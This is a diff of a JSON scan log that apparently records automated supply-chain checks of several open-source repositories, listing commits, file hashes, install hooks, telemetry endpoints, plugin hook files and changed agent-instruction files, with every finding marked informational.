@@ -41436,6 +42896,42 @@
        "file": "phone-host/bundle/assets/dd2783fb27e1272a8bedb85e25854a6a3ba441f2b96f73c0b2167a8fe337420c.wasm"
       }
      ]
+    },
+    {
+     "commit": "03054363b7be7d988b771bd269af9c24b924dd47",
+     "firstRead": "2027-01-01",
+     "checkedAt": "2027-01-01",
+     "regras": 6,
+     "files": 1500,
+     "filesSha256": "3e0ecdce0a5f2d56f3da9a4acc18de30d0b93c68db85a08177ae121d6961f3f1",
+     "reading": {
+      "large": 6,
+      "overLimit": 3300,
+      "binaries": 5,
+      "otherSource": 164,
+      "links": 0,
+      "submodules": 0,
+      "lfs": 0
+     },
+     "findings": [
+      {
+       "id": "pos-instalacao",
+       "level": "info",
+       "file": "ruflo/src/ruvocal/package.json",
+       "linha": 19,
+       "trecho": "\"prepare\": \"husky\""
+      },
+      {
+       "id": "hooks",
+       "level": "info",
+       "file": ".claude-plugin/hooks/hooks.json"
+      },
+      {
+       "id": "binario",
+       "level": "info",
+       "file": "phone-host/bundle/assets/dd2783fb27e1272a8bedb85e25854a6a3ba441f2b96f73c0b2167a8fe337420c.wasm"
+      }
+     ]
     }
    ],
    "released": {
@@ -41493,7 +42989,7 @@
    },
    "provenance": [
     {
-     "package": "npm:claude-flow@3.88.9",
+     "package": "npm:claude-flow@3.88.24",
      "provenance": "declared",
      "builtFrom": "ruvnet/ruflo"
     },
@@ -41555,6 +43051,24 @@
      "findings": []
     }
    ],
+   "released": {
+    "commit": "217c4e3362aa481951a6e1cc8ebde4a468f1074c",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
+    "files": 33,
+    "filesSha256": "b9ce93badf6500f9c20691daa86c355afaeb41e6502530cf381efbcc2aa631dd",
+    "reading": {
+     "large": 0,
+     "overLimit": 0,
+     "binaries": 0,
+     "otherSource": 0,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
+    },
+    "findings": []
+   },
    "provenance": [
     {
      "package": "npm:pnpm@12.23.0",
@@ -41564,11 +43078,11 @@
    ]
   },
   "satnaing/shadcn-admin": {
-   "checkedAt": "2026-12-31",
-   "commit": "b7c59883ce9a1d3960801e6229eeeb8497369b70",
+   "checkedAt": "2027-01-01",
+   "commit": "bea1152642d6a3ef3fc459096b48424e29de08da",
    "regras": 6,
    "files": 27,
-   "filesSha256": "c121248250cadc73e0a246a228f2e9c15715c7170d88abfba5a55f767746dd12",
+   "filesSha256": "d8dae30e2cd9850905b2be96004f3308ac8e60184f613b3bad5a23f377f26e50",
    "reading": {
     "large": 0,
     "overLimit": 0,
@@ -41698,8 +43212,44 @@
       "lfs": 0
      },
      "findings": []
+    },
+    {
+     "commit": "bea1152642d6a3ef3fc459096b48424e29de08da",
+     "firstRead": "2027-01-01",
+     "checkedAt": "2027-01-01",
+     "regras": 6,
+     "files": 27,
+     "filesSha256": "d8dae30e2cd9850905b2be96004f3308ac8e60184f613b3bad5a23f377f26e50",
+     "reading": {
+      "large": 0,
+      "overLimit": 0,
+      "binaries": 0,
+      "otherSource": 218,
+      "links": 0,
+      "submodules": 0,
+      "lfs": 0
+     },
+     "findings": []
     }
    ],
+   "released": {
+    "commit": "de00d9aecf83d50a2aba9770fdf25c4811b39281",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
+    "files": 25,
+    "filesSha256": "ad832b3ff462903de28b3f91c83aee5e816a7d2852e7b1a08f991aa393b28aaa",
+    "reading": {
+     "large": 0,
+     "overLimit": 0,
+     "binaries": 0,
+     "otherSource": 198,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
+    },
+    "findings": []
+   },
    "provenance": [
     {
      "package": "npm:pnpm@12.23.0",
@@ -43187,17 +44737,20 @@
     }
    ],
    "released": {
-    "commit": "19472b6abfe79a308849ae102cc9cfa4d8c25eb5",
-    "firstRead": "2026-12-09",
-    "checkedAt": "2026-12-09",
-    "regras": 4,
-    "files": 1431,
-    "filesSha256": "49b041d4a2f649312eafbe47131064531cffabe76258bb3057303b127247c578",
+    "commit": "fc8bce38de0d36d6ac1d154faaf1f839c625b773",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
+    "files": 1500,
+    "filesSha256": "d0810bbf8cf6956ad77b6db08e032e8d9cd459c29650a519ba8fd4b0fe7091e6",
     "reading": {
-     "large": 11,
-     "overLimit": 0,
+     "large": 12,
+     "overLimit": 145,
      "binaries": 0,
-     "otherSource": 197
+     "otherSource": 201,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
     },
     "findings": [
      {
@@ -43217,9 +44770,9 @@
      {
       "id": "telemetria",
       "level": "info",
-      "file": "services/viewer-host/src/usage.ts",
-      "linha": 16,
-      "trecho": "const DEFAULT_POSTHOG_HOST = 'https://us.i.posthog.com';"
+      "file": "plugin/scripts/codex-capture.cjs",
+      "linha": 14,
+      "trecho": "`)){let n=r.trim().match(/^(\\d+)\\s+(\\d+)\\s+(.*)$/);n&&t.push({pid:Number.parseInt(n[1],10),ppid:Number.parseInt(n[2],10),command:n[3].trim()})}return t}async fu"
      },
      {
       "id": "hooks",
@@ -43228,38 +44781,55 @@
      }
     ],
     "changes": {
-     "from": "b1887292f0eb8026d74f7c23f32c1ca879291e70",
-     "at": "2026-12-16",
+     "from": "19472b6abfe79a308849ae102cc9cfa4d8c25eb5",
+     "at": "2027-01-01",
      "findings": [],
+     "rulesChanged": true,
      "instructions": {
       "files": [
+       ".claude/CLAUDE.md",
+       ".claude/commands/anti-pattern-czar.md",
+       ".claude/skills/claude-mem-core/SKILL.md",
        ".claude/skills/community-sweep/SKILL.md",
-       "claude-mem-cursor/skills/agent-cost-report/SKILL.md",
-       "claude-mem-grok-bot/skills/agent-cost-report/SKILL.md",
-       "cowork/skills/agent-cost-report/SKILL.md",
-       "openclaw/skills/agent-cost-report/SKILL.md",
-       "plugin/skills/agent-cost-report/SKILL.md",
-       "plugin/skills/backup-setup/SKILL.md",
-       "plugin/skills/request-progress/SKILL.md",
-       "plugin/skills/smart-explore/SKILL.md",
-       "plugin/skills/timeline-report/SKILL.md",
-       "plugin/skills/version-bump/SKILL.md",
-       "plugin/skills/weekly-digests/SKILL.md"
+       "AGENTS.md",
+       "claude-mem-cursor/skills/2026/SKILL.md",
+       "claude-mem-grok-bot/skills/2026/SKILL.md",
+       "cowork/skills/2026/SKILL.md",
+       "cowork/skills/mem-search/SKILL.md",
+       "cowork/skills/top-of-mind/SKILL.md",
+       "integrations/goose-plugin/skills/memory/SKILL.md",
+       "openclaw/skills/2026/SKILL.md",
+       "plugin/skills/2026/SKILL.md",
+       "plugin/skills/codex-setup/SKILL.md",
+       "plugin/skills/gbrain/SKILL.md",
+       "plugin/skills/mem-search/SKILL.md",
+       "plugin/skills/mode-creator/SKILL.md",
+       "plugin/skills/mode-creator/references/mode-authoring.md",
+       "plugin/skills/owner-goals/SKILL.md",
+       "plugin/skills/repo-index-trace/SKILL.md"
       ],
-      "lines": 181
+      "lines": 732
      },
-     "added": 222,
-     "removed": 30,
+     "added": 711,
+     "removed": 78,
      "scripts": [],
      "access": {
       "tools": [],
-      "hooks": []
+      "hooks": [
+       "sessionStart",
+       "SessionStart",
+       "UserPromptSubmit",
+       "PostToolUse",
+       "PostToolUseFailure",
+       "Stop",
+       "SessionEnd"
+      ]
      }
     }
    },
    "regras": 6,
    "skipped": "size",
-   "skippedAt": "2026-12-31"
+   "skippedAt": "2027-01-01"
   },
   "upscayl/upscayl": {
    "checkedAt": "2026-12-25",
@@ -43655,32 +45225,33 @@
     }
    ],
    "released": {
-    "commit": "c9cc986c605bf67f9a0ea71b7fcb594462861062",
-    "firstRead": "2026-12-24",
-    "checkedAt": "2026-12-24",
-    "regras": 4,
+    "commit": "3925157a3b3e931f5e8fc8538d2c6ba73568f2b8",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
     "files": 196,
-    "filesSha256": "318a606da956d1d48bfc3c17c7b2314b09d91c35192f2111e06e9858109c0a9a",
+    "filesSha256": "e45de55fba32d4a106b8271fb8bca65fd991874d9d89a5ff1d6775e5d3820437",
     "reading": {
      "large": 0,
      "overLimit": 0,
      "binaries": 0,
-     "otherSource": 8
+     "otherSource": 8,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
     },
     "findings": [],
     "changes": {
-     "from": "ef58ddf64c640beb812532e278d27ffc31f6f963",
-     "at": "2026-12-31",
+     "from": "c9cc986c605bf67f9a0ea71b7fcb594462861062",
+     "at": "2027-01-01",
      "findings": [],
+     "rulesChanged": true,
      "instructions": {
-      "files": [
-       "skills/context7-cli/SKILL.md",
-       "skills/find-docs/SKILL.md"
-      ],
-      "lines": 65
+      "files": [],
+      "lines": 0
      },
-     "added": 11,
-     "removed": 0,
+     "added": 0,
+     "removed": 8,
      "scripts": [],
      "access": {
       "tools": [],
@@ -45060,17 +46631,20 @@
     }
    ],
    "released": {
-    "commit": "02c3fb66c70e944a98a48bd651e301994705a24b",
-    "firstRead": "2026-12-24",
-    "checkedAt": "2026-12-24",
-    "regras": 4,
-    "files": 894,
-    "filesSha256": "1ddf633b8237da976324c37e67c64c195609e9b3c26e493210fb682d6b15b4aa",
+    "commit": "a9ef5575c0232ded3cc5fcdce09bc4cef249d1b5",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
+    "files": 893,
+    "filesSha256": "96d0128964620c4463685ba77b7c6802c7cfa2e1e43606a18f87254edee3d643",
     "reading": {
      "large": 0,
      "overLimit": 0,
      "binaries": 0,
-     "otherSource": 2
+     "otherSource": 2,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
     },
     "findings": [
      {
@@ -45080,35 +46654,36 @@
      }
     ],
     "changes": {
-     "from": "a6ee6549fcabcf4909df1c3dcc7ca02d85a564fc",
-     "at": "2026-12-31",
+     "from": "02c3fb66c70e944a98a48bd651e301994705a24b",
+     "at": "2027-01-01",
      "findings": [],
+     "rulesChanged": true,
      "instructions": {
       "files": [
        "AGENTS.md",
-       "docs/agents.md",
-       "plugins/agent-orchestration/commands/multi-agent-optimize.md",
-       "plugins/blockchain-web3/skills/defi-protocol-templates/references/details.md",
-       "plugins/cicd-automation/commands/workflow-automate.md",
-       "plugins/cicd-automation/skills/deployment-pipeline-design/references/advanced-strategies.md",
-       "plugins/cicd-automation/skills/github-actions-templates/SKILL.md",
-       "plugins/distributed-debugging/commands/debug-trace.md",
-       "plugins/javascript-typescript/skills/nodejs-backend-patterns/references/details.md",
-       "plugins/kubernetes-operations/skills/k8s-security-policies/references/rbac-patterns.md",
-       "plugins/llm-application-dev/agents/ai-engineer.md",
-       "plugins/llm-application-dev/agents/prompt-engineer.md",
-       "plugins/llm-application-dev/commands/langchain-agent.md",
-       "plugins/llm-application-dev/commands/prompt-optimize.md",
-       "plugins/llm-application-dev/skills/langchain-architecture/SKILL.md",
-       "plugins/llm-application-dev/skills/langchain-architecture/references/details.md",
-       "plugins/llm-application-dev/skills/llm-evaluation/references/details.md",
-       "plugins/llm-application-dev/skills/prompt-engineering-patterns/SKILL.md",
-       "plugins/llm-application-dev/skills/prompt-engineering-patterns/references/details.md",
-       "plugins/llm-application-dev/skills/rag-implementation/SKILL.md"
+       "plugins/cloud-infrastructure/skills/istio-traffic-management/SKILL.md",
+       "plugins/cloud-infrastructure/skills/service-mesh-observability/SKILL.md",
+       "plugins/cloud-infrastructure/skills/service-mesh-observability/references/details.md",
+       "plugins/kubernetes-operations/skills/k8s-security-policies/SKILL.md",
+       "plugins/observability-monitoring/commands/slo-implement.md",
+       "plugins/observability-monitoring/skills/grafana-dashboards/SKILL.md",
+       "plugins/protect-mcp/agents/receipt-verifier.md",
+       "plugins/protect-mcp/commands/audit-chain.md",
+       "plugins/protect-mcp/commands/verify-receipt.md",
+       "plugins/protect-mcp/skills/protect-mcp-setup/SKILL.md",
+       "plugins/python-development/skills/python-anti-patterns/SKILL.md",
+       "plugins/python-development/skills/python-design-patterns/references/details.md",
+       "plugins/python-development/skills/python-error-handling/SKILL.md",
+       "plugins/python-development/skills/python-error-handling/references/details.md",
+       "plugins/python-development/skills/python-project-structure/SKILL.md",
+       "plugins/python-development/skills/python-resilience/SKILL.md",
+       "plugins/review-agent-governance/agents/review-policy-author.md",
+       "plugins/review-agent-governance/commands/list-pending.md",
+       "plugins/review-agent-governance/skills/review-agent-setup/SKILL.md"
       ],
-      "lines": 703
+      "lines": 559
      },
-     "added": 6,
+     "added": 0,
      "removed": 0,
      "scripts": [],
      "access": {
@@ -45427,11 +47002,11 @@
    }
   },
   "zenbu-labs/terminal-browser": {
-   "checkedAt": "2026-12-31",
-   "commit": "4c1bc59fadc078774128fb08935b69edf16e4252",
+   "checkedAt": "2027-01-01",
+   "commit": "088de66d03cc21a4e14b7240121aad1a53d46bf3",
    "regras": 6,
    "files": 575,
-   "filesSha256": "e0f7613efdc91e89f1036d93018a18ce48d99dd6e336d1497665ef237fe2ec32",
+   "filesSha256": "09af91d753d8fcde92ef5490239897ef19235b3a9b37e4efefdb5304f95f5ef1",
    "reading": {
     "large": 0,
     "overLimit": 0,
@@ -46377,20 +47952,66 @@
        "file": "pixel/examples/shell/vendor/ghostty-vt.wasm"
       }
      ]
+    },
+    {
+     "commit": "088de66d03cc21a4e14b7240121aad1a53d46bf3",
+     "firstRead": "2027-01-01",
+     "checkedAt": "2027-01-01",
+     "regras": 6,
+     "files": 575,
+     "filesSha256": "09af91d753d8fcde92ef5490239897ef19235b3a9b37e4efefdb5304f95f5ef1",
+     "reading": {
+      "large": 0,
+      "overLimit": 0,
+      "binaries": 1,
+      "otherSource": 65,
+      "links": 0,
+      "submodules": 0,
+      "lfs": 0
+     },
+     "findings": [
+      {
+       "id": "pos-instalacao",
+       "level": "info",
+       "file": "browser/package.json",
+       "linha": 8,
+       "trecho": "\"postinstall\": \"bash ../scripts/copy-react-grab.sh\","
+      },
+      {
+       "id": "telemetria",
+       "level": "info",
+       "file": "browser/src/telemetry.ts",
+       "linha": 18,
+       "trecho": "const POSTHOG_ORIGIN = process.env.TERMINAL_BROWSER_TELEMETRY_ORIGIN ?? \"https://eu.i.posthog.com\";"
+      },
+      {
+       "id": "hooks",
+       "level": "info",
+       "file": "claude-code-plugin/hooks/hooks.json"
+      },
+      {
+       "id": "binario",
+       "level": "info",
+       "file": "pixel/examples/shell/vendor/ghostty-vt.wasm"
+      }
+     ]
     }
    ],
    "released": {
-    "commit": "083e8c1e4f4acb4471727d313a5f92dc81e1198a",
-    "firstRead": "2026-12-24",
-    "checkedAt": "2026-12-24",
-    "regras": 4,
+    "commit": "19ebbe5de374b9fd4ff09dd9fae6efbe09c2222c",
+    "firstRead": "2026-12-25",
+    "checkedAt": "2026-12-25",
+    "regras": 6,
     "files": 416,
-    "filesSha256": "4e3054f17c7c7e15620df1f9a96ba42c70fa5a7629ba3b7ebf2f69bbbf6eb53f",
+    "filesSha256": "1c66579d8cbdc6ace708be3e6771b4eedc268eeafc1fbab9b6a6a3dfc85fb6c5",
     "reading": {
      "large": 0,
      "overLimit": 0,
      "binaries": 1,
-     "otherSource": 57
+     "otherSource": 57,
+     "links": 0,
+     "submodules": 0,
+     "lfs": 0
     },
     "findings": [
      {
@@ -46419,14 +48040,15 @@
      }
     ],
     "changes": {
-     "from": "40b2bf0185350f49e4b90ef899c7dd9989720d95",
-     "at": "2026-12-31",
+     "from": "083e8c1e4f4acb4471727d313a5f92dc81e1198a",
+     "at": "2027-01-01",
      "findings": [],
+     "rulesChanged": true,
      "instructions": {
       "files": [],
       "lines": 0
      },
-     "added": 0,
+     "added": 3,
      "removed": 0,
      "scripts": [],
      "access": {
